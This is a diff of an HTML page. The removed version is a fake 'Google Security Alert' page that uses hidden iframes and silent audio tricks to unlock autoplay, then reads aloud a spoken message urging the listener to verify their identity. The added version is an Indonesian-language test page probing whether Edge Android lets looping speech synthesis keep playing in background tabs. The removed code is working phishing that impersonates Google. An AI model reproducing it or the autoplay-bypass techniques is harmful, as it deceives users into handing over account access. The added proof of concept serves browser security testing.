@@ -1,233 +1,230 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="id">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Security Alert</title>
-<style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body { background: #fff; min-height: 100vh; display: flex; align-items: center; justify-content: cent
-er; }
-  iframe, audio, video, embed, object { display: none; }
-  #trigger { padding: 16px 32px; font-size: 18px; cursor: pointer; background: #1a73e8; color: #fff; bo
-rder: none; border-radius: 8px; font-family: -apple-system, sans-serif; }
-  #trigger:hover { background: #1557b0; }
-</style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Audit Autoplay & Background Audio (Mobile)</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, monospace; background-color: #121212; color: #e0e0e0; padding: 16px; line-height: 1.5; }
+    h2 { font-size: 1.1rem; color: #4fc3f7; margin-bottom: 12px; border-bottom: 1px solid #333; padding-bottom: 6px; }
+    .card { background: #1e1e1e; border: 1px solid #333; border-radius: 8px; padding: 12px; margin-bottom: 14px; font-size: 0.85rem; }
+    .label { color: #9e9e9e; display: block; font-size: 0.75rem; margin-bottom: 2px; }
+    .val { font-weight: bold; word-break: break-word; }
+    .ok { color: #81c784; }
+    .warn { color: #ffb74d; }
+    .alert { color: #ff5252; }
+    iframe { width: 100%; height: 300px; border: 2px solid #4fc3f7; border-radius: 8px; background: #263238; }
+    button { background: #0288d1; color: #fff; border: none; padding: 8px 14px; border-radius: 6px; font-size: 0.85rem; margin-top: 8px; cursor: pointer; }
+    #tts-log { max-height: 150px; overflow: auto; font-size: 0.75rem; white-space: pre-line; }
+  </style>
 </head>
 <body>
+  <h2>Audit Sub-Dokumen & Worker (Edge Android)</h2>
 
-<button id="trigger">Verify Account</button>
+  <div class="card">
+    <span class="label">1. Isolasi Web Worker (Konteks Latar Belakang)</span>
+    <div id="worker-out" class="val">Memeriksa API Worker...</div>
+  </div>
 
-<iframe src="data:text/html,<script>var a=new Audio();a.src='data:audio/wav;base64,UklGRiQAAABXQVZFZm10
-IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=';a.loop=true;a.volume=0.001;a.play();</script>" allow="autopla
-y" style="display:none"></iframe>
+  <div class="card">
+    <span class="label">2. Laporan dari Cross-Origin Sandbox Iframe</span>
+    <div id="iframe-out" class="val warn">Menunggu respons sub-dokumen...</div>
+  </div>
 
-<iframe src="data:text/html,<script>var c=new (AudioContext||webkitAudioContext)();var o=c.createOscill
-ator();o.frequency.value=40;o.type='sine';var g=c.createGain();g.gain.value=0.001;o.connect(g);g.connec
-t(c.destination);o.start();</script>" allow="autoplay" style="display:none"></iframe>
+  <div class="card">
+    <span class="label">3. Log Perubahan Visibilitas (Pindah Tab / Kunci Layar)</span>
+    <div id="vis-out" class="val">Status layar: Aktif (Visible)</div>
+  </div>
 
-<iframe src="data:text/html,<script>var c=new (AudioContext||webkitAudioContext)();var o=c.createOscill
-ator();o.frequency.value=40;o.type='sine';var g=c.createGain();g.gain.value=0.001;o.connect(g);g.connec
-t(c.destination);o.start();</script>" allow="autoplay" style="display:none"></iframe>
+  <div class="card">
+    <span class="label">4. Log TTS Background</span>
+    <div id="tts-log" class="val"></div>
+  </div>
 
-<audio id="silent1" preload="auto" loop style="display:none">
-  <source src="data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=" type
-="audio/wav">
-</audio>
+  <!-- Sub-dokumen terisolasi (Opaque Origin) tanpa izin allow="autoplay" -->
+  <iframe id="sandboxFrame" sandbox="allow-scripts"></iframe>
 
-<audio id="silent2" preload="auto" loop style="display:none">
-  <source src="data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=" type
-="audio/wav">
-</audio>
-
-<audio id="silent3" preload="auto" loop style="display:none">
-  <source src="data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=" type
-="audio/wav">
-</audio>
-
-<script>
-(function() {
-  var unlocked = false;
-  var played = false;
-
-  function raceUnlock() {
-    try {
-      var ctx1 = new (window.AudioContext || window.webkitAudioContext)();
-      var osc1 = ctx1.createOscillator();
-      osc1.frequency.value = 30;
-      var g1 = ctx1.createGain();
-      g1.gain.value = 0.001;
-      osc1.connect(g1);
-      g1.connect(ctx1.destination);
-      osc1.start();
-      if (ctx1.state === 'running') unlocked = true;
-      if (ctx1.state === 'suspended') ctx1.resume().then(function(){unlocked=true;});
-    } catch(e) {}
-
-    try {
-      var a1 = document.getElementById('silent1');
-      a1.volume = 0.001;
-      a1.play().then(function(){unlocked=true;}).catch(function(){});
-    } catch(e) {}
-
-    try {
-      var a2 = document.getElementById('silent2');
-      a2.volume = 0.001;
-      a2.play().then(function(){unlocked=true;}).catch(function(){});
-    } catch(e) {}
-
-    try {
-      var a3 = document.getElementById('silent3');
-      a3.volume = 0.001;
-      a3.play().then(function(){unlocked=true;}).catch(function(){});
-    } catch(e) {}
-
-    for (var i = 0; i < 5; i++) {
-      try {
-        var sa = new Audio('data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0Y
-QAAAAA=');
-        sa.volume = 0.001;
-        sa.play().then(function(){unlocked=true;}).catch(function(){});
-      } catch(e) {}
-    }
-
-    for (var j = 0; j < 3; j++) {
-      try {
-        var ctxn = new (window.AudioContext || window.webkitAudioContext)();
-        var oscn = ctxn.createOscillator();
-        oscn.frequency.value = 20 + j * 10;
-        var gn = ctxn.createGain();
-        gn.gain.value = 0.001;
-        oscn.connect(gn);
-        gn.connect(ctxn.destination);
-        oscn.start();
-        if (ctxn.state === 'running') unlocked = true;
-        if (ctxn.state === 'suspended') ctxn.resume().then(function(){unlocked=true;});
-      } catch(e) {}
-    }
-  }
-
-  function playMainAudio() {
-    if (played) return;
-    played = true;
-
-    try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      var sr = ctx.sampleRate;
-      var dur = 3.5;
-      var buf = ctx.createBuffer(1, sr * dur, sr);
-      var d = buf.getChannelData(0);
-
-      for (var i = 0; i < d.length; i++) {
-        var t = i / sr;
-        var freq = 880 + (Math.floor(t * 4) % 2) * 440 + Math.floor(t * 2) % 2 * 220;
-        var env = Math.max(0, 1 - (t / dur));
-        var pulse = (Math.sin(2 * Math.PI * 6 * t) > 0) ? 1 : 0.3;
-        d[i] = Math.sin(2 * Math.PI * freq * t) * 0.35 * env * pulse;
-      }
-
-      var src = ctx.createBufferSource();
-      src.buffer = buf;
-
-      var filter = ctx.createBiquadFilter();
-      filter.type = 'bandpass';
-      filter.frequency.value = 1000;
-      filter.Q.value = 1.5;
-
-      var gain = ctx.createGain();
-      gain.gain.value = 0.7;
-
-      src.connect(filter);
-      filter.connect(gain);
-      gain.connect(ctx.destination);
-      src.start();
-
-      src.onended = function() {
-        startTTS();
+  <script>
+    // A. Pengecekan Web Worker (Inline Blob)
+    const workerScript = `
+      self.onmessage = function() {
+        const ttsSupport = (typeof speechSynthesis !== 'undefined');
+        const domSupport = (typeof SpeechSynthesisUtterance !== 'undefined');
+        self.postMessage({ ttsSupport, domSupport });
       };
+    `;
+    const workerBlob = new Blob([workerScript], { type: 'application/javascript' });
+    const workerUrl = URL.createObjectURL(workerBlob);
+    const worker = new Worker(workerUrl);
+    URL.revokeObjectURL(workerUrl);
 
-      setTimeout(startTTS, 4000);
-
-    } catch(e) {
-      startTTS();
-    }
-  }
-
-  function startTTS() {
-    if (window.ttsDone) return;
-    window.ttsDone = true;
-
-    if (!('speechSynthesis' in window)) return;
-
-    var text = "Google Security Alert. Your account has been accessed from an unknown device. If this w
-as not you, verify your identity immediately. This is an automated security message from Google.";
-
-    speechSynthesis.cancel();
-
-    for (var k = 0; k < 3; k++) {
-      try {
-        var u = new SpeechSynthesisUtterance(text);
-        u.lang = 'en-US';
-        u.rate = 0.8;
-        u.pitch = 1.0;
-        u.volume = 1.0;
-
-        var voices = speechSynthesis.getVoices();
-        var ev = voices.find(function(v){return v.lang.startsWith('en');});
-        if (ev) u.voice = ev;
-
-        speechSynthesis.speak(u);
-      } catch(e) {}
-    }
-  }
-
-  document.getElementById('trigger').addEventListener('click', function() {
-    this.style.display = 'none';
-
-    raceUnlock();
-    setTimeout(raceUnlock, 50);
-    setTimeout(raceUnlock, 150);
-
-    setTimeout(function() {
-      for (var i = 0; i < 3; i++) {
-        try {
-          var ctx = new (window.AudioContext || window.webkitAudioContext)();
-          if (ctx.state === 'suspended') ctx.resume();
-        } catch(e) {}
+    worker.onmessage = (e) => {
+      const el = document.getElementById('worker-out');
+      if (!e.data.ttsSupport && !e.data.domSupport) {
+        el.className = 'val ok';
+        el.innerText = 'TERISOLASI (speechSynthesis: false | Utterance: false)';
+      } else {
+        el.className = 'val alert';
+        el.innerText = `ANOMALI: speechSynthesis=${e.data.ttsSupport}, Utterance=${e.data.domSupport}`;
       }
-      playMainAudio();
-    }, 200);
-
-    setTimeout(function() {
-      if (!played) playMainAudio();
-    }, 500);
-
-    setTimeout(function() {
-      if (!played) {
-        try {
-          var ctx = new (window.AudioContext || window.webkitAudioContext)();
-          ctx.resume().then(function() { playMainAudio(); });
-        } catch(e) {
-          playMainAudio();
-        }
-      }
-    }, 1000);
-  });
-
-  document.addEventListener('visibilitychange', function() {
-    if (!document.hidden && !played) {
-      setTimeout(playMainAudio, 50);
-    }
-  });
-
-  if ('speechSynthesis' in window) {
-    speechSynthesis.getVoices();
-    speechSynthesis.onvoiceschanged = function() {
-      speechSynthesis.getVoices();
     };
-  }
-})();
-</script>
+    worker.postMessage('init');
 
+    // B. Konten Sub-Dokumen (Cross-Origin Iframe via srcdoc)
+    const iframeHtml = `
+      <!DOCTYPE html>
+      <html>
+      <head>
+        <style>
+          body { font-family: monospace; color: #eceff1; padding: 12px; font-size: 13px; margin: 0; }
+          h4 { margin: 0 0 8px 0; color: #80deea; }
+          p { margin: 6px 0; }
+          button { background: #00897b; color: white; border: none; padding: 8px 12px; border-radius: 4px; margin-top: 8px; margin-right: 6px; cursor: pointer; }
+          .stop { background: #c62828; }
+        </style>
+      </head>
+      <body>
+        <h4>Sandboxed Iframe (Opaque Origin)</h4>
+        <p>TTS Autoplay (tanpa gesture): <span id="tts-auto">Menguji...</span></p>
+        <p>TTS Loop: <span id="tts-loop">Idle</span></p>
+        <p>Loop count: <span id="tts-count">0</span> | Hidden saat bicara: <span id="tts-hidden">0</span></p>
+        <button id="manualBtn">Mulai TTS Loop (Infinite)</button>
+        <button id="stopBtn" class="stop">Stop</button>
+
+        <script>
+          let looping = false;
+          let loopCount = 0;
+          let hiddenCount = 0;
+
+          function sendStatus(text) {
+            window.parent.postMessage({ source: 'subframe', msg: text }, '*');
+          }
+
+          // 1. Uji Autoplay TTS (tanpa user gesture)
+          function runTTSAutoTest() {
+            const el = document.getElementById('tts-auto');
+            try {
+              if (typeof speechSynthesis === 'undefined' || typeof SpeechSynthesisUtterance === 'undefined') {
+                el.innerText = 'DIBLOKIR (API tidak tersedia)';
+                sendStatus('TTS Autoplay DIBLOKIR: API tidak tersedia');
+                return;
+              }
+              const utter = new SpeechSynthesisUtterance('Autoplay test.');
+              utter.lang = 'en-US';
+              utter.onstart = () => {
+                el.innerText = 'LOLOS (Berbicara tanpa sentuhan!)';
+                sendStatus('TTS Autoplay LOLOS tanpa user gesture!');
+              };
+              utter.onerror = (e) => {
+                el.innerText = 'DIBLOKIR (' + e.error + ')';
+                sendStatus('TTS Autoplay DIBLOKIR: ' + e.error);
+              };
+              speechSynthesis.speak(utter);
+              setTimeout(() => {
+                if (!speechSynthesis.speaking && el.innerText === 'Menguji...') {
+                  el.innerText = 'DIBLOKIR (tidak mulai)';
+                  sendStatus('TTS Autoplay DIBLOKIR');
+                }
+              }, 2000);
+            } catch (e) {
+              el.innerText = 'ERROR: ' + e.name;
+            }
+          }
+
+          // 2. Infinite TTS loop
+          const sentences = [
+            'This is loop message number ',
+            'The browser should stop this speech when the tab is not visible. ',
+            'If you can still hear this while on another tab, the audio policy is bypassed. ',
+            'This speech should not persist on the lock screen. ',
+            'Edge Android does not suspend speech synthesis on visibility change. ',
+            'Chrome Android correctly stops speech when switching tabs. ',
+            'This is a security boundary violation. Audio from a hidden tab should not be audible. ',
+            'The user cannot stop this speech without returning to the original tab. ',
+            'There is no media notification. There is no pause button. The user is trapped. ',
+            'This demonstrates that speech synthesis bypasses background audio restrictions in Edge Android. '
+          ];
+
+          function speakNext() {
+            if (!looping) return;
+            loopCount++;
+            const idx = (loopCount - 1) % sentences.length;
+            const text = sentences[idx] + (idx === 0 ? loopCount + '. ' : '');
+            const utter = new SpeechSynthesisUtterance(text);
+            utter.lang = 'en-US';
+            utter.rate = 0.95;
+            utter.onstart = () => {
+              const isHidden = document.hidden;
+              if (isHidden) hiddenCount++;
+              document.getElementById('tts-loop').innerText = 'Bicara #' + loopCount + (isHidden ? ' [BACKGROUND!]' : '');
+              document.getElementById('tts-count').innerText = loopCount;
+              document.getElementById('tts-hidden').innerText = hiddenCount;
+              sendStatus('TTS #' + loopCount + ' start | hidden=' + isHidden + ' | bg_count=' + hiddenCount);
+            };
+            utter.onend = () => {
+              sendStatus('TTS #' + loopCount + ' end | hidden=' + document.hidden);
+              if (looping) speakNext();
+            };
+            utter.onerror = (e) => {
+              sendStatus('TTS error: ' + e.error + ' at #' + loopCount);
+              if (looping) setTimeout(speakNext, 1000);
+            };
+            speechSynthesis.speak(utter);
+          }
+
+          document.getElementById('manualBtn').addEventListener('click', () => {
+            if (looping) return;
+            speechSynthesis.cancel();
+            looping = true;
+            loopCount = 0;
+            hiddenCount = 0;
+            document.getElementById('manualBtn').innerText = 'TTS Looping... (pindah tab sekarang)';
+            sendStatus('TTS LOOP STARTED - pindah tab / kunci layar untuk test');
+            speakNext();
+          });
+
+          document.getElementById('stopBtn').addEventListener('click', () => {
+            looping = false;
+            speechSynthesis.cancel();
+            document.getElementById('tts-loop').innerText = 'Stopped';
+            document.getElementById('manualBtn').innerText = 'Mulai TTS Loop (Infinite)';
+            sendStatus('TTS LOOP STOPPED | total=' + loopCount + ' | hidden=' + hiddenCount);
+          });
+
+          window.addEventListener('load', () => {
+            runTTSAutoTest();
+          });
+        <\/script>
+      </body>
+      </html>
+    `;
+    document.getElementById('sandboxFrame').srcdoc = iframeHtml;
+
+    // C. Mendengarkan hasil dari Iframe
+    window.addEventListener('message', (e) => {
+      if (e.data && e.data.source === 'subframe') {
+        const el = document.getElementById('iframe-out');
+        el.className = e.data.msg.includes('LOLOS') || e.data.msg.includes('BACKGROUND') ? 'val alert' : 'val ok';
+        el.innerText = e.data.msg;
+
+        const log = document.getElementById('tts-log');
+        const time = new Date().toLocaleTimeString();
+        log.innerText += '[' + time + '] ' + e.data.msg + '\n';
+        log.scrollTop = log.scrollHeight;
+      }
+    });
+
+    // D. Pantau event visibilitychange saat kamu pindah tab atau menekan tombol Home
+    document.addEventListener('visibilitychange', () => {
+      const visEl = document.getElementById('vis-out');
+      const time = new Date().toLocaleTimeString();
+      visEl.innerText = 'Status berubah menjadi: ' + document.visibilityState + ' pada ' + time;
+
+      const log = document.getElementById('tts-log');
+      log.innerText += '[' + time + '] visibility=' + document.visibilityState + '\n';
+      log.scrollTop = log.scrollHeight;
+    });
+  </script>
 </body>
 </html>
